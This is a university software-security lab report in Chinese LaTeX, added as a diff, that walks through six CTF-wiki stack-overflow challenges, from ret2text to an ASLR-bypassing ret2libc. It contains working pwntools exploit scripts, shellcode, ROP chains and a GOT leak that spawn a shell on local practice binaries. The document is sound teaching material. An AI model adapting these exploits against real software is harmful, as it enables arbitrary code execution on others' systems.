@@ -1,0 +1,400 @@
+\documentclass[12pt,a4paper]{article}
+\usepackage[UTF8]{ctex}
+\usepackage{geometry}
+\usepackage{graphicx}
+\usepackage{listings}
+\usepackage{xcolor}
+\usepackage{hyperref}
+\usepackage{booktabs}
+\usepackage{fancyhdr}
+\usepackage{enumitem}
+\usepackage{amsmath}
+\usepackage{fontspec}
+
+\geometry{left=2.5cm,right=2.5cm,top=2.5cm,bottom=2.5cm}
+
+% 设置代码样式
+\lstset{
+    basicstyle=\ttfamily\small,
+    keywordstyle=\color{blue}\bfseries,
+    commentstyle=\color{gray},
+    stringstyle=\color{red},
+    showstringspaces=false,
+    numbers=left,
+    numberstyle=\tiny\color{gray},
+    breaklines=true,
+    frame=single,
+    backgroundcolor=\color{gray!10},
+    captionpos=b,
+    xleftmargin=2em,
+    xrightmargin=2em,
+}
+
+% 设置页眉页脚
+\pagestyle{fancy}
+\fancyhf{}
+\fancyhead[L]{实验2A：栈溢出与ROP利用}
+\fancyhead[R]{软件与系统安全}
+\fancyfoot[C]{\thepage}
+
+\hypersetup{
+    colorlinks=true,
+    linkcolor=black,
+    urlcolor=blue,
+    citecolor=blue
+}
+
+\title{\textbf{实验2A：栈溢出与ROP利用\\技术报告}}
+\author{中国科学院大学\\软件与系统安全课程}
+\date{\today}
+
+\begin{document}
+
+\maketitle
+\thispagestyle{empty}
+
+\begin{abstract}
+本实验深入探讨了栈溢出漏洞及返回导向编程(ROP)利用技术。通过6个递进式的实战题目，系统学习了从基础的返回地址覆盖到高级的ASLR绕过技术。实验涵盖了现代二进制保护机制(NX、Canary、ASLR)的绕过方法，包括ret2text、ret2shellcode、ret2syscall和ret2libc等典型攻击技术。所有利用代码使用Python pwntools框架实现，完整代码已开源至Git仓库。
+\end{abstract}
+
+\newpage
+\tableofcontents
+\newpage
+
+\section{实验背景}
+
+\subsection{栈溢出原理}
+栈溢出是一种常见的内存安全漏洞，当程序向栈上的缓冲区写入的数据超过其分配大小时，会覆盖相邻的内存区域，包括返回地址、栈帧指针等关键数据。攻击者可以利用这一特性控制程序执行流。
+
+\subsection{ROP技术概述}
+返回导向编程(Return-Oriented Programming, ROP)是一种高级利用技术，通过串联程序中已有的指令片段（gadgets）来构造任意计算逻辑。ROP技术能够有效绕过NX（Non-eXecutable）等代码执行保护机制。
+
+\subsection{保护机制}
+现代操作系统和编译器提供了多种二进制保护机制：
+\begin{itemize}[leftmargin=2em]
+    \item \textbf{NX (No-eXecute)}: 将数据段标记为不可执行，防止shellcode直接执行
+    \item \textbf{Stack Canary}: 在栈帧中插入随机值，函数返回前检测栈是否被破坏
+    \item \textbf{ASLR (Address Space Layout Randomization)}: 随机化进程地址空间布局
+    \item \textbf{PIE (Position Independent Executable)}: 使程序代码段地址随机化
+\end{itemize}
+
+\section{实验环境}
+
+\subsection{软件环境}
+\begin{itemize}[leftmargin=2em]
+    \item 操作系统：Linux 5.15.0-139-generic (x86\_64)
+    \item Python版本：3.x
+    \item 利用框架：pwntools
+    \item 调试工具：gdb, objdump, readelf
+\end{itemize}
+
+\subsection{目标程序}
+实验使用6个32位ELF二进制文件，来自CTF-wiki的ctf-challenges仓库：
+\begin{table}[h]
+\centering
+\begin{tabular}{lll}
+\toprule
+\textbf{程序名} & \textbf{保护机制} & \textbf{攻击类型} \\
+\midrule
+ret2text & NX only & 返回到代码段 \\
+ret2shellcode & 无NX & 注入shellcode \\
+ret2syscall & NX, 静态链接 & 系统调用链 \\
+ret2libc1 & NX & libc函数利用 \\
+ret2libc2 & NX & 两阶段libc利用 \\
+ret2libc3 & NX + ASLR & 信息泄露 + libc \\
+\bottomrule
+\end{tabular}
+\caption{实验目标程序及保护机制}
+\end{table}
+
+\section{实验内容}
+
+\subsection{Level 1: ret2text}
+
+\subsubsection{漏洞分析}
+目标程序使用不安全的\texttt{gets()}函数，存在明显的栈溢出漏洞。程序中包含未被调用的危险函数（地址\texttt{0x0804863a}），可直接利用。
+
+\subsubsection{利用思路}
+\begin{enumerate}[leftmargin=2em]
+    \item 通过动态调试或模式匹配确定溢出偏移量：112字节
+    \item 构造payload覆盖返回地址为目标函数地址
+    \item 触发栈溢出，劫持控制流到shellcode执行点
+\end{enumerate}
+
+\subsubsection{关键代码}
+\begin{lstlisting}[language=Python, caption=ret2text利用脚本]
+#!/usr/bin/env python3
+from pwn import *
+
+context(arch='i386', os='linux')
+p = process('./ret2text')
+
+target_addr = 0x0804863a  # 危险函数地址
+offset = 112              # 溢出偏移
+
+payload = flat([
+    b'A' * offset,        # 填充到返回地址
+    target_addr           # 覆盖返回地址
+])
+
+p.sendline(payload)
+p.interactive()
+\end{lstlisting}
+
+\subsection{Level 2: ret2shellcode}
+
+\subsubsection{漏洞分析}
+目标程序关闭了NX保护，栈上数据可执行。程序将输入读入\texttt{buf2}（地址\texttt{0x804a080}），该区域具有可执行权限。
+
+\subsubsection{利用思路}
+\begin{enumerate}[leftmargin=2em]
+    \item 生成标准\texttt{execve("/bin/sh")}的shellcode
+    \item 将shellcode写入可执行的\texttt{buf2}区域
+    \item 覆盖返回地址为\texttt{buf2}起始地址
+\end{enumerate}
+
+\subsubsection{关键代码}
+\begin{lstlisting}[language=Python, caption=ret2shellcode利用脚本]
+#!/usr/bin/env python3
+from pwn import *
+
+context(arch='i386', os='linux')
+p = process('./ret2shellcode')
+
+buf2_addr = 0x804a080     # 可执行缓冲区
+shellcode = asm(shellcraft.sh())  # 生成shellcode
+offset = 104
+
+payload = shellcode.ljust(offset, b'\x90') + p32(buf2_addr)
+
+p.sendline(payload)
+p.interactive()
+\end{lstlisting}
+
+\subsection{Level 3: ret2syscall}
+
+\subsubsection{漏洞分析}
+目标程序开启了NX保护且静态链接，无法直接执行shellcode或调用动态库函数。需要利用程序内现有的gadgets构造系统调用。
+
+\subsubsection{利用思路}
+构造\texttt{execve("/bin/sh", NULL, NULL)}系统调用需要：
+\begin{itemize}[leftmargin=2em]
+    \item \texttt{eax = 0xb} (execve系统调用号)
+    \item \texttt{ebx = "/bin/sh"地址}
+    \item \texttt{ecx = 0, edx = 0}
+    \item 执行\texttt{int 0x80}指令
+\end{itemize}
+
+通过ROPgadget工具在程序中查找合适的gadgets并串联。
+
+\subsubsection{关键代码}
+\begin{lstlisting}[language=Python, caption=ret2syscall ROP链构造]
+#!/usr/bin/env python3
+from pwn import *
+
+p = process('./ret2syscall')
+
+# Gadgets地址
+pop_eax_ret = 0x080bb196          # pop eax; ret
+pop_edx_ecx_ebx_ret = 0x0806eb90  # pop edx; pop ecx; pop ebx; ret
+int_0x80 = 0x08049421             # int 0x80
+binsh = 0x80be408                 # "/bin/sh"字符串
+
+offset = 112
+
+payload = flat([
+    b'A' * offset,
+    pop_eax_ret, 0xb,             # eax = 11 (execve)
+    pop_edx_ecx_ebx_ret,
+    0, 0, binsh,                   # edx=0, ecx=0, ebx="/bin/sh"
+    int_0x80                       # 触发系统调用
+])
+
+p.sendline(payload)
+p.interactive()
+\end{lstlisting}
+
+\subsection{Level 4: ret2libc1}
+
+\subsubsection{漏洞分析}
+程序开启NX保护，动态链接libc。可利用PLT表中的\texttt{system()}函数，程序中已存在\texttt{"/bin/sh"}字符串。
+
+\subsubsection{利用思路}
+\begin{enumerate}[leftmargin=2em]
+    \item 定位\texttt{system@plt}地址
+    \item 定位\texttt{"/bin/sh"}字符串地址
+    \item 构造payload：覆盖返回地址为\texttt{system}，参数为\texttt{"/bin/sh"}地址
+\end{enumerate}
+
+\subsubsection{调用约定}
+32位程序函数调用栈结构：
+\begin{lstlisting}[frame=none, numbers=none]
+[返回地址] <- 被覆盖为system@plt
+[伪返回地址] <- 通常填充0xdeadbeef
+[参数1: "/bin/sh"地址]
+\end{lstlisting}
+
+\subsection{Level 5: ret2libc2}
+
+\subsubsection{漏洞分析}
+程序中不存在\texttt{"/bin/sh"}字符串，需要动态构造。利用\texttt{gets()}函数向可写区域写入字符串。
+
+\subsubsection{利用思路}
+采用两阶段攻击：
+\begin{enumerate}[leftmargin=2em]
+    \item 第一阶段：调用\texttt{gets()}向\texttt{buf2}写入\texttt{"/bin/sh"}
+    \item 第二阶段：调用\texttt{system(buf2)}获取shell
+\end{enumerate}
+
+\subsubsection{关键技术}
+使用\texttt{pop ebx; ret}等gadgets清理栈，实现函数链式调用。
+
+\subsection{Level 6: ret2libc3}
+
+\subsubsection{漏洞分析}
+程序开启ASLR，libc基址每次运行都随机化。需要先泄露libc地址，计算真实基址后再构造利用链。
+
+\subsubsection{利用思路}
+\begin{enumerate}[leftmargin=2em]
+    \item \textbf{信息泄露阶段}：
+        \begin{itemize}
+            \item 利用\texttt{puts@plt}打印\texttt{puts@got}内容
+            \item 从输出中解析puts函数真实地址
+            \item 计算libc基址：\texttt{base = puts\_addr - puts\_offset}
+        \end{itemize}
+    \item \textbf{利用阶段}：
+        \begin{itemize}
+            \item 计算\texttt{system}和\texttt{"/bin/sh"}真实地址
+            \item 构造第二次payload调用\texttt{system("/bin/sh")}
+        \end{itemize}
+\end{enumerate}
+
+\subsubsection{关键代码}
+\begin{lstlisting}[language=Python, caption=ASLR绕过 - 信息泄露]
+#!/usr/bin/env python3
+from pwn import *
+
+p = process('./ret2libc3')
+
+puts_plt = 0x08048460
+puts_got = 0x0804a018
+main_addr = 0x080485ab
+offset = 112
+
+# 第一阶段：泄露puts地址
+payload1 = flat([
+    b'A' * offset,
+    puts_plt,
+    main_addr,  # 返回main继续利用
+    puts_got    # puts参数
+])
+
+p.sendline(payload1)
+p.recvuntil(b'Can you find it !?')
+puts_addr = u32(p.recv(4))
+
+# 计算libc基址和目标地址
+libc_base = puts_addr - 0x64080  # puts偏移
+system_addr = libc_base + 0x37a30
+binsh_addr = libc_base + 0x191e1a
+
+# 第二阶段：调用system
+payload2 = flat([
+    b'A' * offset,
+    system_addr,
+    0xdeadbeef,
+    binsh_addr
+])
+
+p.sendline(payload2)
+p.interactive()
+\end{lstlisting}
+
+\section{技术总结}
+
+\subsection{关键技术点}
+\begin{enumerate}[leftmargin=2em]
+    \item \textbf{栈溢出偏移计算}：
+        \begin{itemize}
+            \item 静态分析：通过IDA/Ghidra分析栈帧结构
+            \item 动态调试：使用cyclic模式字符串定位
+            \item 计算公式：offset = buffer\_size + saved\_ebp(4字节)
+        \end{itemize}
+
+    \item \textbf{Gadget搜索与利用}：
+        \begin{itemize}
+            \item 使用ROPgadget/ropper等工具搜索
+            \item 优先选择无副作用的简洁gadgets
+            \item 注意gadget地址对齐要求
+        \end{itemize}
+
+    \item \textbf{ASLR绕过策略}：
+        \begin{itemize}
+            \item GOT表泄露：利用PLT/GOT机制泄露函数地址
+            \item 栈地址泄露：格式化字符串等漏洞
+            \item 部分覆盖：32位系统ASLR熵较低时可爆破
+        \end{itemize}
+
+    \item \textbf{32位调用约定}：
+        \begin{itemize}
+            \item 参数通过栈传递，从右到左压栈
+            \item 返回值存储在eax寄存器
+            \item 链式调用需清理栈参数
+        \end{itemize}
+\end{enumerate}
+
+\subsection{实验难点}
+\begin{itemize}[leftmargin=2em]
+    \item ret2libc3中libc版本识别：需要匹配目标系统libc版本
+    \item 多阶段ROP链调试：gadgets串联易出错，需仔细验证
+    \item 远程利用适配：本地和远程环境差异（libc版本、ASLR熵）
+\end{itemize}
+
+\section{实验收获}
+
+\subsection{技能提升}
+\begin{enumerate}[leftmargin=2em]
+    \item 深入理解了ELF文件结构、程序加载过程和内存布局
+    \item 掌握了现代二进制保护机制的原理和绕过方法
+    \item 熟练使用pwntools、gdb、ROPgadget等安全工具
+    \item 学会了从基础到高级的完整漏洞利用流程
+\end{enumerate}
+
+\subsection{安全意识}
+\begin{itemize}[leftmargin=2em]
+    \item 认识到不安全函数（gets、strcpy等）的巨大危害
+    \item 理解了纵深防御思想：单一保护机制不足以抵御攻击
+    \item 学会了从攻击者视角审视代码安全性
+\end{itemize}
+
+\section{参考资料}
+
+\begin{enumerate}[leftmargin=2em]
+    \item CTF-wiki: \url{https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/basic-rop/}
+    \item pwntools Documentation: \url{https://docs.pwntools.com/}
+    \item 《程序员的自我修养——链接、装载与库》
+    \item 《深入理解计算机系统》(CSAPP) 第3章
+\end{enumerate}
+
+\section{附录}
+
+\subsection{完整代码}
+所有利用脚本已开源至Git仓库，包含：
+\begin{itemize}[leftmargin=2em]
+    \item 6个完整的Python利用脚本
+    \item 详细的代码注释和使用说明
+    \item 目标二进制文件及分析结果
+    \item 完整的Git提交历史
+\end{itemize}
+
+\subsection{运行环境要求}
+\begin{lstlisting}[language=bash, caption=环境配置]
+# 安装pwntools
+pip3 install pwntools
+
+# 运行利用脚本
+python3 exploit/01_ret2text.py
+python3 exploit/06_ret2libc3.py
+\end{lstlisting}
+
+\end{document}
